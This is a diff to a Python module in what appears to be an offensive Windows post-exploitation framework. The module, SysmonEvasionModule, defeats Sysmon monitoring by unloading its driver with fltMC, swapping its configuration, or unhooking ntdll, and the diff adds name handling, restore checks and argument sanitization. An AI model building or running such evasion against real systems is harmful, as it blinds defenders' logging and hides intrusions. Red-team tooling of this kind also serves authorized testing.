@@ -52,13 +52,18 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
 # ---------------------------------------------------------------------------
 
-_SYSMON_SERVICE_NAMES = ["Sysmon", "Sysmon64"]
-_SYSMON_DRIVER_NAMES = ["SysmonDrv", "Sysmon64Drv"]
+# Sysmon can be installed with custom service and driver names using
+# the -d flag (e.g., sysmon64.exe -i -d MyDriver).  The default names
+# are listed here, but we also perform fltMC-based detection to catch
+# renamed installations.
+_SYSMON_SERVICE_NAMES = ["Sysmon", "Sysmon64", "sysmon", "sysmon64"]
+_SYSMON_DRIVER_NAMES = ["SysmonDrv", "Sysmon64Drv", "sysmondrv", "sysmon64drv"]
 
 # PowerShell: DLL unhooking (restore ntdll.dll from disk)
 _UNHOOK_NTDLL_PS = textwrap.dedent(r"""
@@ -365,23 +370,31 @@ class SysmonEvasionModule(BaseModule):
         """Restore Sysmon to its previous state."""
         if self._technique_used == "unload_driver":
             # Reload the Sysmon driver
+            driver = self._sysmon_driver_name or "SysmonDrv"
             _, _, rc = await self._exec(
                 session,
-                f'fltMC.exe load {self._sysmon_driver_name}',
+                f'fltMC.exe load {driver}',
             )
             if rc != 0:
                 # Try starting the service which should also load driver
+                svc = self._sysmon_service_name or "Sysmon"
                 _, _, rc2 = await self._exec(
                     session,
-                    f'sc start {self._sysmon_service_name}',
+                    f'sc start {svc}',
                 )
-                return rc2 == 0
-            return rc == 0
+                if rc2 != 0:
+                    return False
+                # Verify driver is loaded again
+                stdout, _, _ = await self._exec(session, 'fltMC.exe 2>nul')
+                return driver.lower() in (stdout or "").lower()
+            return True
 
         elif self._technique_used == "modify_config":
             if self._original_config_path:
-                # Restore original configuration
-                sysmon_exe = self._find_sysmon_exe()
+                # Find the actual Sysmon executable path on the target
+                sysmon_exe = await self._find_sysmon_path(session)
+                if not sysmon_exe:
+                    sysmon_exe = self._find_sysmon_exe()
                 _, _, rc = await self._exec(
                     session,
                     f'"{sysmon_exe}" -c "{self._original_config_path}"',
@@ -416,6 +429,14 @@ class SysmonEvasionModule(BaseModule):
         However, it is also highly detectable and requires admin.
         """
         driver_name = self._sysmon_driver_name or "SysmonDrv"
+
+        # Sanitize driver name
+        try:
+            sanitize_command_arg(driver_name)
+        except ValueError as exc:
+            output_lines.append(f"[-] Invalid driver name: {exc}")
+            return False
+
         output_lines.append(f"[*] Technique: Unload Sysmon Driver ({driver_name})")
         output_lines.append("[!] WARNING: This is highly detectable")
 
